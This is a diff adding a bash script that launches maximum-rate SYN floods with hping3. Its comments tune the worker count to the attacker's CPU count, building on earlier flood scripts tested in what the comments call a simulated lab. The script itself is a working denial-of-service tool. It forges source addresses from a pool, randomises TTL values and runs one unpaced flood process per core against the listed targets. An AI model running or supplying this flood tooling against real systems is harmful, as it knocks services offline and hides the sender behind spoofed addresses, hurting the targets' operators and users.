@@ -1,0 +1,70 @@
+#!/bin/bash
+# Maximum rate flood, sized to the attacker host's own CPU count rather
+# than the source pool.
+#
+# attack_mp (2026-12-09) found that one unpaced hping3 --flood process per
+# source overwhelms a small attacker VM once the process count passes its
+# CPU count: hping3 --flood busy-loops in user space, so processes beyond
+# the core count fight each other for the same cycles and raise load
+# without raising delivered packets. attack_mp_jittered's fix was lower
+# per-worker intensity across many workers, which solved CPU contention
+# but reads as a different problem on a 1 vCPU victim: in this project's
+# simulated lab environment it delivered about 4,300 pps / 30 Mbps and the
+# victim was never observed to degrade.
+#
+# This script takes the opposite shape: as many unpaced --flood processes
+# as the attacker has CPUs (one target each, not spread across the whole
+# source pool), so every core sends at its own maximum rate with no
+# contention, concentrated at a smaller number of targets instead of
+# diluted across the full target and protocol spread attack_mp and
+# attack_mp_jittered both use. Source addresses still rotate through the
+# pool, one per worker, each flooding one target for the full duration.
+#
+# Usage: ./attack_max_flood [targets_file] [source_ips_file] [duration_seconds] [workers] [payload_bytes]
+# workers defaults to nproc on the attacker host. payload_bytes defaults
+# to 0 (smallest packet, maximum packets per second); a larger value
+# tests bandwidth instead.
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-150}"
+WORKERS="${4:-$(nproc)}"
+PAYLOAD="${5:-0}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
+mapfile -t SOURCES < <(printf '%s\n' "${ALL_SOURCES[@]}" | shuf -n "$WORKERS")
+[[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
+
+PIDS=()
+i=0
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+    ttl=$(( RANDOM % 64 + 40 ))
+
+    # SYN, the cheapest packet hping3 can send per cycle, for the highest
+    # packets per second one process can push. --data pads the payload for
+    # the bandwidth profile; omitted (PAYLOAD=0) it is hping3's own default
+    # size.
+    if [ "$PAYLOAD" -gt 0 ]; then
+        hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" --data "$PAYLOAD" --flood "$dst_ip" \
+            > "/tmp/maxflood_${src}.log" 2>&1 &
+    else
+        hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" --flood "$dst_ip" \
+            > "/tmp/maxflood_${src}.log" 2>&1 &
+    fi
+    PIDS+=($!)
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} unpaced SYN flood(s) (payload ${PAYLOAD}B) across ${#TARGETS[@]} target(s), one worker per CPU."
+echo "Running for ${DURATION}s..."
+sleep "$DURATION"
+
+echo "Stopping..."
+kill "${PIDS[@]}" 2>/dev/null || true
+wait 2>/dev/null || true
+echo "Done."
